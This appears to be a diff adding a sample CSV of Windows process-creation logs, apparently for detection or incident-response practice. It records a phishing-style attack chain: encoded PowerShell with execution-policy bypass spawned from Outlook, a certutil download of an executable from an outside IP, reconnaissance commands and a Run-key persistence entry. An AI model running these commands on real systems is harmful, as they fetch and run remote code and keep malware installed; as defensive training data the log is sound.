@@ -1,0 +1,7 @@
+timestamp,hostname,user,event_id,parent_process,process_name,command_line,process_path,severity
+2026-06-02T08:41:13Z,WIN-MKT-024,marketing_user,4688,OUTLOOK.EXE,powershell.exe,powershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand SQBFAFgA...,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,High
+2026-06-02T08:41:29Z,WIN-MKT-024,marketing_user,4688,powershell.exe,certutil.exe,certutil.exe -urlcache -split -f hxxp://198.51.100.77/update.dat C:\Users\marketing_user\AppData\Local\Temp\update.exe,C:\Windows\System32\certutil.exe,High
+2026-06-02T08:42:03Z,WIN-MKT-024,marketing_user,4688,certutil.exe,update.exe,C:\Users\marketing_user\AppData\Local\Temp\update.exe,C:\Users\marketing_user\AppData\Local\Temp\update.exe,High
+2026-06-02T08:43:15Z,WIN-MKT-024,marketing_user,4688,update.exe,cmd.exe,cmd.exe /c whoami && ipconfig,C:\Windows\System32\cmd.exe,Medium
+2026-06-02T08:44:19Z,WIN-MKT-024,marketing_user,4688,update.exe,reg.exe,reg.exe add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v Updater /t REG_SZ /d C:\Users\marketing_user\AppData\Local\Temp\update.exe,C:\Windows\System32\reg.exe,High
+2026-06-02T09:15:01Z,WIN-FIN-011,finance_user,4688,explorer.exe,powershell.exe,powershell.exe Get-Process,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,Low
